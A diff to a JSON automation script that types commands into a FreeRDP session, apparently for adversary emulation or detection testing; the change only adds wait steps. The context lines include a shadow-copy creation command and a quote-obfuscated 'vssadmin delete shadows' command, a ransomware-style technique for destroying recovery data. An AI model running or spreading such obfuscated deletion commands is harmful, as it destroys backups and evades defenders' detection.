@@ -12,6 +12,10 @@
    "where": "body"
   },
   {
+   "do": "wait",
+   "s": 1.2
+  },
+  {
    "do": "type",
    "text": "Invoke-CimMethod -ClassName Win32_ShadowCopy -MethodName Create -Arguments @{Volume='C:\\'} | Select-Object ReturnValue, ShadowID"
   },
@@ -29,6 +33,10 @@
    "where": "body"
   },
   {
+   "do": "wait",
+   "s": 1.2
+  },
+  {
    "do": "type",
    "text": "cmd /c 'vssadmin del\"\"ete sha\"dows\" /for=C: /oldest /quiet'"
   },
@@ -44,6 +52,10 @@
    "do": "focus",
    "win": "FreeRDP",
    "where": "body"
+  },
+  {
+   "do": "wait",
+   "s": 1.2
   },
   {
    "do": "type",
